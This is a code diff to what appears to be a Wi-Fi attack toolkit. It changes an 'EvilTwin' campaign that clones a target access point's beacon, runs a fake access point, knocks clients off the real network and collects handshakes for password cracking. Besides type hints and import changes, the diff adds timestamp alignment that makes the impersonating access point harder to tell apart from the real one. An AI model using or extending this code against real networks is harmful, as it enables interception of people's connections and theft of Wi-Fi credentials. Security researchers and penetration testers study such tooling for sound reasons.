@@ -13,10 +13,11 @@ from typing import Optional
 from wifit3.dot11 import str_to_mac
 from wifit3.dot11.ap import beacon_clone
 from wifit3.dot11.csa import build_csa_beacon
+from wifit3.dot11.pmf import PmfPosture
 from wifit3.dot11.rsn import SAE_AKM_SUITES
 from wifit3.crack.handshake import PSK_CAPTURE_AKMS, crackable_captures
-from wifit3.dot11.pmf import PmfPosture
 from wifit3.models import AccessPoint
+from wifit3.wlan.array import WlanArray
 from wifit3.campaigns.campaign import Campaign
 from wifit3.campaigns.eviltwin.fake_ap import FakeAP
 from wifit3.campaigns.eviltwin.punter import Punter, PuntMode, BURST_SIZE, FRAME_GAP_SEC
@@ -57,12 +58,12 @@ class EvilTwinInput:
 
 
 class EvilTwinCampaign(Campaign):
-    button_id = "btn-eviltwin"
-    key = "eviltwin"
-    idle_label = "EvilTwin"
-    run_label = "Stop EvilTwin"
-    idle_variant = "primary"
-    run_variant = "error"
+    button_id: str = "btn-eviltwin"
+    key: str = "eviltwin"
+    idle_label: str = "EvilTwin"
+    run_label: str = "Stop EvilTwin"
+    idle_variant: str = "primary"
+    run_variant: str = "error"
 
     @classmethod
     def visible(cls, ap: AccessPoint) -> bool:
@@ -94,7 +95,7 @@ class EvilTwinCampaign(Campaign):
                 f"[dim]probes: {stats.probes_direct} direct · "
                 f"{stats.probes_wildcard} wildcard[/dim]"]
 
-    def __init__(self, array, target, evil_input: EvilTwinInput):
+    def __init__(self, array: WlanArray, target: AccessPoint, evil_input: EvilTwinInput):
         if not target.last_beacon_frame:
             raise ValueError("EvilTwin needs a captured beacon to clone; none seen yet.")
         if not target.ssid:
@@ -112,6 +113,8 @@ class EvilTwinCampaign(Campaign):
         self.real_beacon = target.last_beacon_frame
         self.twin_beacon = beacon_clone(self.real_beacon, self.twin_channel,
                                         None if self.same_bssid else str_to_mac(self.twin_bssid))
+        target_tsf = int.from_bytes(self.real_beacon[24:32], "little")
+        self.tsf_zero = target.last_beacon_time - target_tsf / 1_000_000
         self.punter = self._make_punter(evil_input, target.bssid)
         self.fakeap: Optional[FakeAP] = None
         self.captured = False
@@ -127,7 +130,8 @@ class EvilTwinCampaign(Campaign):
     async def _loop(self) -> None:
         self.captures_before_start = self._crackable_captures()
         self.fakeap = FakeAP(self.twin_iface, str_to_mac(self.twin_bssid), self.ssid_bytes,
-                             self.twin_channel, self.twin_beacon, rx_source=self.twin_iface,
+                             self.twin_channel, self.twin_beacon, self.tsf_zero,
+                             rx_source=self.twin_iface,
                              record_m1=self.array.record_injected_eapol)
         if self.same_bssid:
             self.array.ignore_stray_beacons(self.twin_bssid, self.twin_channel)
